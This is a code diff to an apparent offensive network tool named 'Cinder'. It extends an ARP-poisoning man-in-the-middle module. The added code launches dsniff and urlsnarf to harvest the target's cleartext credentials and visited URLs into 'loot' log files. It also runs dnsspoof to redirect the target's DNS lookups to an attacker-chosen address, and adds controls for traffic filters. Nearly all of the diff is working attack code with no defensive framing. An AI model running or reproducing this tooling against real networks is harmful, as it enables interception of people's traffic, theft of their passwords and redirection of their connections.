@@ -18,6 +18,7 @@ import ipaddress
 import json
 import os
 import re
+import shlex
 import signal
 import subprocess
 import threading
@@ -29,7 +30,7 @@ from pathlib import Path
 from .capability import run, tool
 
 REQUIRED = ("arpspoof",)
-OPTIONAL = ("tcpdump",)
+OPTIONAL = ("tcpdump", "dsniff", "urlsnarf", "dnsspoof")
 MAC_RE = re.compile(r"^[0-9a-fA-F]{2}(?::[0-9a-fA-F]{2}){5}$")
 _VIRTUAL = ("lo", "docker", "br-", "veth", "virbr", "tailscale", "tun", "tap",
             "zt", "wg", "dummy")
@@ -72,7 +73,8 @@ def recover(paths, log=None) -> bool:
             continue
         text = cmd.replace(b"\x00", b" ").decode("utf-8", "replace")
         iface = str(data.get("iface", ""))
-        if "arpspoof" not in text and "tcpdump" not in text:
+        tools = ("arpspoof", "tcpdump", "dsniff", "urlsnarf", "dnsspoof")
+        if not any(name in text for name in tools):
             continue
         if iface and iface not in text:
             continue
@@ -261,12 +263,51 @@ def capture_argv(iface: str, path: Path) -> list[str]:
     return ["tcpdump", "-i", iface, "-n", "-s", "0", "-U", "-w", str(path)]
 
 
-def traffic_argv(iface: str, target: str = "") -> list[str]:
+def traffic_argv(iface: str, expression: str = "") -> list[str]:
     """Line-buffered summary of the forwarded traffic for the live screen."""
     argv = ["tcpdump", "-i", iface, "-n", "-l", "-q", "-t"]
-    if target:
-        argv += ["host", target]
+    if expression:
+        argv += shlex.split(expression)
     return argv
+
+
+def harvest_argv(iface: str, target: str) -> dict[str, list[str]]:
+    """Cleartext credential and HTTP-URL sniffers, scoped to the target."""
+    return {
+        "dsniff": ["stdbuf", "-oL", "-eL", "dsniff", "-c", "-i", iface,
+                   "host", target],
+        # urlsnarf has no pcap-filter argument, so the reader filters the CLF
+        # client address instead.
+        "urlsnarf": ["stdbuf", "-oL", "-eL", "urlsnarf", "-n", "-i", iface],
+    }
+
+
+def dnsspoof_argv(iface: str, target: str, hosts: str = "") -> list[str]:
+    argv = ["stdbuf", "-oL", "-eL", "dnsspoof", "-i", iface]
+    if hosts:
+        argv += ["-f", hosts]
+    argv += ["host", target]
+    return argv
+
+
+def dns_hosts_text(domains: str, ip: str) -> str:
+    """Hosts(5) lines for dnsspoof; one hostname per line, wildcards allowed."""
+    names = [item.strip() for item in domains.replace(",", " ").split()
+             if item.strip()]
+    if not names:
+        return ""
+    return "".join(f"{ip} {name}\n" for name in names)
+
+
+def normalize_filter(expression: str) -> str:
+    value = " ".join(str(expression or "").split())
+    if len(value) > 200:
+        raise MitmError("filter is too long")
+    try:
+        shlex.split(value)
+    except ValueError as exc:
+        raise MitmError(f"invalid filter: {exc}")
+    return value
 
 
 def _read_forward() -> str:
@@ -341,6 +382,81 @@ def _traffic_loop(sess: "Session") -> None:
 
 
 @dataclass
+class Feed:
+    """Bounded text feed shared by one or more sniffer processes."""
+
+    saved: str = ""
+    maxlen: int = 400
+    lines: deque = field(default_factory=deque)
+    count: int = 0
+    _lock: object = field(default_factory=threading.Lock, repr=False)
+    _handle: object = field(default=None, repr=False)
+
+    def __post_init__(self) -> None:
+        self.lines = deque(self.lines or [], maxlen=self.maxlen)
+        if self.saved:
+            try:
+                self._handle = Path(self.saved).open("a", encoding="utf-8")
+                os.chmod(self.saved, 0o600)
+            except OSError:
+                self._handle = None
+
+    def add(self, line: str) -> None:
+        with self._lock:
+            self.lines.append(line)
+            self.count += 1
+            if self._handle is not None:
+                self._handle.write(line + "\n")
+                if self.count % 25 == 0:
+                    self._handle.flush()
+
+    def snapshot(self) -> list[str]:
+        return list(self.lines)
+
+    def clear(self) -> None:
+        with self._lock:
+            self.lines.clear()
+
+    def close(self) -> None:
+        with self._lock:
+            handle, self._handle = self._handle, None
+        if handle is not None:
+            try:
+                handle.flush()
+                handle.close()
+            except Exception:
+                pass
+
+
+def _feed_loop(proc, feed: Feed, prefix: str = "") -> None:
+    if proc is None or proc.stdout is None:
+        return
+    try:
+        for raw in proc.stdout:
+            line = raw.rstrip("\r\n")
+            if line:
+                feed.add(prefix + line)
+    except Exception:
+        pass
+
+
+def _urls_loop(proc, feed: Feed, target: str) -> None:
+    """urlsnarf emits CLF lines; keep the ones requested by our target."""
+    if proc is None or proc.stdout is None:
+        return
+    try:
+        for raw in proc.stdout:
+            line = raw.rstrip("\r\n")
+            if not line:
+                continue
+            client = line.split(" ", 1)[0]
+            if client == target:
+                feed.add("[url] " + line)
+    except Exception:
+        pass
+
+
+@dataclass
 class Session:
     iface: str = ""
     target_ip: str = ""
@@ -364,6 +480,21 @@ class Session:
                                  repr=False)
     traffic_count: int = 0
     traffic_saved: str = ""
+
+    harvest: bool = False
+    harvest_saved: str = ""
+    harvest_feed: Feed | None = field(default=None, repr=False)
+    harvest_procs: list = field(default_factory=list, repr=False)
+    harvest_threads: list = field(default_factory=list, repr=False)
+
+    dns: bool = False
+    dns_domains: str = ""
+    dns_ip: str = ""
+    dns_hosts: str = ""
+    dns_saved: str = ""
+    dns_proc: object = field(default=None, repr=False)
+    dns_thread: object = field(default=None, repr=False)
+    dns_feed: Feed | None = field(default=None, repr=False)
 
     @property
     def uptime(self) -> float:
@@ -415,6 +546,85 @@ def traffic_clear() -> None:
         sess.traffic_lines.clear()
 
 
+def harvest_copy() -> list[str]:
+    sess = _SESSION
+    if sess is None or sess.harvest_feed is None:
+        return []
+    return sess.harvest_feed.snapshot()
+
+
+def harvest_total() -> int:
+    sess = _SESSION
+    if sess is None or sess.harvest_feed is None:
+        return 0
+    return sess.harvest_feed.count
+
+
+def harvest_active() -> bool:
+    sess = _SESSION
+    if sess is None or not sess.running or not sess.harvest:
+        return False
+    return any(proc.poll() is None for proc in sess.harvest_procs)
+
+
+def harvest_clear() -> None:
+    sess = _SESSION
+    if sess is not None and sess.harvest_feed is not None:
+        sess.harvest_feed.clear()
+
+
+def _dns_summary(sess: "Session | None") -> str:
+    if sess is None or not sess.dns:
+        return ""
+    return f"{sess.dns_domains or '*'} -> {sess.dns_ip}"
+
+
+def dns_summary() -> str:
+    return _dns_summary(_SESSION)
+
+
+def _stop_proc(proc, timeout: float = 2.0) -> None:
+    if proc is None:
+        return
+    try:
+        proc.terminate()
+    except Exception:
+        pass
+    try:
+        proc.wait(timeout=timeout)
+    except Exception:
+        try:
+            proc.kill()
+        except Exception:
+            pass
+
+
+def set_traffic_filter(expression: str) -> str:
+    """Restart only the live-feed tcpdump with a new BPF expression."""
+    sess = _SESSION
+    if sess is None or not sess.running:
+        raise MitmError("no running session")
+    if sess.traffic_proc is None:
+        raise MitmError("traffic feed is not running")
+    value = normalize_filter(expression)
+    window = sess.traffic_thread
+    _stop_proc(sess.traffic_proc)
+    sess.traffic_proc = None
+    if window is not None:
+        window.join(timeout=2)
+        sess.traffic_thread = None
+    try:
+        sess.traffic_proc = _spawn_reader(traffic_argv(sess.iface, value))
+    except OSError as exc:
+        raise MitmError(f"cannot restart the traffic feed: {exc}")
+    sess.traffic_filter = value
+    sess.traffic_thread = threading.Thread(
+        target=_traffic_loop, args=(sess,), daemon=True,
+        name="cinder-mitm-traffic")
+    sess.traffic_thread.start()
+    return value or "all traffic"
+
+
 def _validate(iface: str, target: str, gw: str) -> None:
     if not iface or not _iface_exists(iface):
         raise MitmError("pick a network interface")
@@ -432,7 +642,9 @@ def _validate(iface: str, target: str, gw: str) -> None:
 
 
 def start(paths, iface: str, target: str, gw: str,
-          capture: bool = True, traffic: bool = True) -> Session:
+          capture: bool = True, traffic: bool = True,
+          harvest: bool = False, dns: bool = False,
+          dns_domains: str = "", dns_ip: str = "") -> Session:
     """Start poisoning both directions.  Raises MitmError on failure."""
     global _SESSION
     with _LOCK:
@@ -466,6 +678,26 @@ def start(paths, iface: str, target: str, gw: str,
 
         use_capture = bool(capture) and tool("tcpdump") is not None
         use_traffic = bool(traffic) and tool("tcpdump") is not None
+        use_harvest = bool(harvest) and (tool("dsniff") is not None
+                                         or tool("urlsnarf") is not None)
+        use_dns = bool(dns) and tool("dnsspoof") is not None
+        dns_domains_value = ""
+        dns_ip_value = ""
+        dns_hosts_text_value = ""
+        if use_dns:
+            dns_domains_value = " ".join(
+                (dns_domains or "*").replace(",", " ").split()) or "*"
+            try:
+                dns_ip_value = str(ipaddress.IPv4Address(dns_ip or own))
+            except ValueError:
+                raise MitmError("DNS answer must be an IPv4 address")
+            if dns_ip_value == target:
+                raise MitmError("DNS answer cannot be the target")
+            if dns_domains_value != "*" or dns_ip_value != own:
+                dns_hosts_text_value = dns_hosts_text(dns_domains_value,
+                                                      dns_ip_value)
+                if not dns_hosts_text_value:
+                    raise MitmError("DNS spoof needs at least one domain")
         root = loot_dir(paths)
         stamp = _stamp()
         log_path = root / f"mitm-{stamp}.log"
@@ -485,7 +717,9 @@ def start(paths, iface: str, target: str, gw: str,
             gateway_ip=gw, gateway_mac=gateway_mac,
             capture=use_capture, previous_forward=previous,
             log_path=str(log_path), started=time.monotonic(), running=True,
-            log_handle=handle,
+            log_handle=handle, traffic_filter=f"host {target}",
+            harvest=use_harvest, dns=use_dns,
+            dns_domains=dns_domains_value, dns_ip=dns_ip_value,
         )
         if use_capture:
             sess.capture_path = str(root / f"capture-{stamp}.pcap")
@@ -502,6 +736,30 @@ def start(paths, iface: str, target: str, gw: str,
                 os.chmod(sess.traffic_saved, 0o600)
             except OSError:
                 pass
+        if use_harvest:
+            sess.harvest_saved = str(root / f"harvest-{stamp}.log")
+            try:
+                Path(sess.harvest_saved).touch(mode=0o600, exist_ok=True)
+                os.chmod(sess.harvest_saved, 0o600)
+            except OSError:
+                pass
+        if use_dns:
+            sess.dns_saved = str(root / f"dns-{stamp}.log")
+            try:
+                Path(sess.dns_saved).touch(mode=0o600, exist_ok=True)
+                os.chmod(sess.dns_saved, 0o600)
+            except OSError:
+                pass
+            if dns_hosts_text_value:
+                sess.dns_hosts = str(root / f"dns-{stamp}.hosts")
+                try:
+                    Path(sess.dns_hosts).write_text(dns_hosts_text_value,
+                                                    encoding="utf-8")
+                    os.chmod(sess.dns_hosts, 0o600)
+                except OSError as exc:
+                    handle.close()
+                    _write_forward(previous)
+                    raise MitmError(f"cannot write {sess.dns_hosts}: {exc}")
 
         header = [
             f"# Cinder MITM {time.strftime('%Y-%m-%d %H:%M:%S')}",
@@ -511,6 +769,8 @@ def start(paths, iface: str, target: str, gw: str,
             f"# forward   {previous} -> 1",
             f"# capture   {sess.capture_path or 'off'}",
             f"# traffic   {sess.traffic_saved or 'off'}",
+            f"# harvest   {sess.harvest_saved or 'off'}",
+            f"# dns       {_dns_summary(sess) or 'off'}",
             "",
         ]
         handle.write("\n".join(header) + "\n")
@@ -527,7 +787,7 @@ def start(paths, iface: str, target: str, gw: str,
                 handle.flush()
                 sess.procs.append(_spawn(argv, handle))
             if use_traffic:
-                argv = traffic_argv(iface, target)
+                argv = traffic_argv(iface, sess.traffic_filter)
                 handle.write("$ " + " ".join(argv) + "\n")
                 handle.flush()
                 sess.traffic_proc = _spawn_reader(argv)
@@ -535,9 +795,44 @@ def start(paths, iface: str, target: str, gw: str,
                     target=_traffic_loop, args=(sess,), daemon=True,
                     name="cinder-mitm-traffic")
                 sess.traffic_thread.start()
+            if use_harvest:
+                sess.harvest_feed = Feed(sess.harvest_saved)
+                commands = {
+                    name: argv
+                    for name, argv in harvest_argv(iface, target).items()
+                    if tool(name) is not None
+                }
+                for name, argv in commands.items():
+                    handle.write("$ " + " ".join(argv) + "\n")
+                    handle.flush()
+                    proc = _spawn_reader(argv)
+                    sess.harvest_procs.append(proc)
+                    if name == "urlsnarf":
+                        worker = threading.Thread(
+                            target=_urls_loop, args=(proc, sess.harvest_feed,
+                                                     target),
+                            daemon=True, name="cinder-mitm-urls")
+                    else:
+                        worker = threading.Thread(
+                            target=_feed_loop, args=(proc, sess.harvest_feed,
+                                                     f"[{name}] "),
+                            daemon=True, name=f"cinder-mitm-{name}")
+                    sess.harvest_threads.append(worker)
+                    worker.start()
+            if use_dns:
+                argv = dnsspoof_argv(iface, target, sess.dns_hosts)
+                handle.write("$ " + " ".join(argv) + "\n")
+                handle.flush()
+                sess.dns_feed = Feed(sess.dns_saved)
+                sess.dns_proc = _spawn_reader(argv)
+                sess.dns_thread = threading.Thread(
+                    target=_feed_loop, args=(sess.dns_proc, sess.dns_feed,
+                                             "[dns] "),
+                    daemon=True, name="cinder-mitm-dns")
+                sess.dns_thread.start()
         except OSError as exc:
             _teardown(sess, "spawn failed: " + str(exc))
-            raise MitmError(f"cannot start arpspoof: {exc}")
+            raise MitmError(f"cannot start the MITM tools: {exc}")
 
         time.sleep(0.35)
         dead = [proc for proc in sess.procs if proc.poll() is not None]
@@ -549,13 +844,32 @@ def start(paths, iface: str, target: str, gw: str,
             sess.traffic_lines.append("!traffic feed exited during startup")
             handle.write("# traffic feed exited during startup\n")
             handle.flush()
+        for proc in sess.harvest_procs:
+            if proc.poll() is not None:
+                sess.harvest = False
+                if sess.harvest_feed is not None:
+                    sess.harvest_feed.add("!sniffer exited during startup")
+                handle.write("# sniffer exited during startup\n")
+                handle.flush()
+                break
+        if sess.dns_proc is not None and sess.dns_proc.poll() is not None:
+            sess.dns = False
+            if sess.dns_feed is not None:
+                sess.dns_feed.add("!dnsspoof exited during startup")
+            handle.write("# dnsspoof exited during startup\n")
+            handle.flush()
 
         _SESSION = sess
         atexit.register(stop)
+        pids = [proc.pid for proc in sess.procs]
+        pids += [proc.pid for proc in sess.harvest_procs]
+        if sess.traffic_proc is not None:
+            pids.append(sess.traffic_proc.pid)
+        if sess.dns_proc is not None:
+            pids.append(sess.dns_proc.pid)
         state = {
             "pid": os.getpid(),
-            "pids": [proc.pid for proc in sess.procs]
-            + ([sess.traffic_proc.pid] if sess.traffic_proc else []),
+            "pids": pids,
             "iface": iface,
             "target": target,
             "gateway": gw,
@@ -592,25 +906,30 @@ def _teardown(sess: Session, reason: str = "") -> None:
             except Exception:
                 pass
     sess.procs = []
-    traffic = sess.traffic_proc
-    if traffic is not None:
-        try:
-            traffic.terminate()
-        except Exception:
-            pass
-        try:
-            traffic.wait(timeout=2)
-        except Exception:
-            try:
-                traffic.kill()
-            except Exception:
-                pass
-        sess.traffic_proc = None
+    _stop_proc(sess.traffic_proc)
+    sess.traffic_proc = None
     thread = sess.traffic_thread
     if thread is not None:
         thread.join(timeout=2)
         sess.traffic_thread = None
     sess.traffic = False
+    for proc in sess.harvest_procs:
+        _stop_proc(proc)
+    sess.harvest_procs = []
+    for worker in sess.harvest_threads:
+        worker.join(timeout=2)
+    sess.harvest_threads = []
+    if sess.harvest_feed is not None:
+        sess.harvest_feed.close()
+    sess.harvest = False
+    _stop_proc(sess.dns_proc)
+    sess.dns_proc = None
+    if sess.dns_thread is not None:
+        sess.dns_thread.join(timeout=2)
+        sess.dns_thread = None
+    if sess.dns_feed is not None:
+        sess.dns_feed.close()
+    sess.dns = False
     if sess.previous_forward in ("0", "1"):
         _write_forward(sess.previous_forward)
     sess.running = False
@@ -681,8 +1000,16 @@ def status_lines(paths=None) -> list[str]:
             state = "live" if traffic_active() else (
                 "stopped" if sess.running else "idle")
             rows.append(f"traffic    {state} · {sess.traffic_count} packets")
+            if sess.traffic_filter:
+                rows.append(f"filter     {sess.traffic_filter}")
             if sess.traffic_saved:
                 rows.append(f"feed log   {sess.traffic_saved}")
+        if sess.harvest:
+            state = "live" if harvest_active() else (
+                "stopped" if sess.running else "idle")
+            rows.append(f"harvest    {state} · {harvest_total()} lines")
+        if sess.dns:
+            rows.append(f"dns spoof  {_dns_summary(sess)}")
         rows.append("")
     rows += ["# tools"]
     for name, ok in available().items():
